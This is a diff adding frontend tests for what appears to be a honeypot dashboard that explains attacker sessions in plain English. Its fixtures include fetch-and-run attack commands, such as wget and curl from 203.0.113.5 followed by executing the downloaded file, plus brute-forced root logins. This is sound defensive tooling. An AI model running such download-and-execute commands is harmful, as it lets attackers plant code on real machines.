@@ -69,6 +69,26 @@ describe("SessionDrawer", () => {
     expect(within(dialog).getByText(/ingress tool transfer/i)).toBeInTheDocument();
   });
 
+  it("explains each command and opens with what the session did", () => {
+    render(
+      <SessionDrawer
+        {...drawerProps}
+        data={{
+          ...data,
+          events: [
+            data.events[1],
+            { ...data.events[2], command: "wget http://203.0.113.5/y.sh" },
+            { ...data.events[2], command: "sh y.sh" },
+          ],
+        }}
+      />
+    );
+    expect(screen.getByText("The attacker logged in as root, downloaded y.sh from 203.0.113.5 and tried to run it.")).toBeInTheDocument();
+    expect(screen.getByText("Downloads y.sh from 203.0.113.5")).toBeInTheDocument();
+    // Only known because an earlier command fetched it.
+    expect(screen.getByText("Runs the downloaded file y.sh")).toBeInTheDocument();
+  });
+
   it("moves focus to the close button so keyboard users land inside", () => {
     render(<SessionDrawer {...drawerProps} />);
     expect(screen.getByRole("button", { name: /close session timeline/i })).toHaveFocus();
@@ -401,6 +421,32 @@ describe("FeaturedAttack", () => {
     expect(screen.getByText("./a")).toBeInTheDocument();
     // Each step is a command of its own.
     expect(screen.getByText(/6 commands in/)).toBeInTheDocument();
+  });
+
+  it("says in plain English what each step does, and sums up the session", () => {
+    withReducedMotion();
+    render(<FeaturedAttack {...props} data={{
+      session: attack.session,
+      events: [
+        { timestamp: "2026-08-16T10:00:00Z", command: null, username: "admin", password: "admin", tags: [] },
+        { timestamp: "2026-08-16T10:00:05Z", command: null, username: "root", password: "123456", tags: [] },
+        { timestamp: "2026-08-16T10:00:20Z", command: "wget http://203.0.113.5/a; curl -O http://203.0.113.5/a; ./a; frobnicate", username: null, password: null, tags: [] },
+      ],
+    }} />);
+    expect(screen.getByText("The attacker logged in as root, downloaded a from 203.0.113.5 and tried to run it.")).toBeInTheDocument();
+    expect(screen.getByText("Tries this username and password")).toBeInTheDocument();
+    expect(screen.getByText("Gets in with this username and password")).toBeInTheDocument();
+    // wget and curl for the same file say it once.
+    expect(screen.getAllByText("Downloads a from 203.0.113.5")).toHaveLength(1);
+    expect(screen.getByText("Runs the downloaded file a")).toBeInTheDocument();
+    // The step nobody is sure about stands alone.
+    expect(screen.getByText("frobnicate").closest(".min-w-0").textContent).toBe("  frobnicate");
+  });
+
+  it("keeps an explanation hidden, but in place, until its step has been typed", () => {
+    // First render of an animated replay: nothing has been typed yet.
+    render(<FeaturedAttack {...props} data={{ session: attack.session, events: [attack.events[2]] }} />);
+    expect(screen.getByText(/^Downloads y/)).toHaveClass("invisible");
   });
 
   it("collapses events ingested more than once", () => {
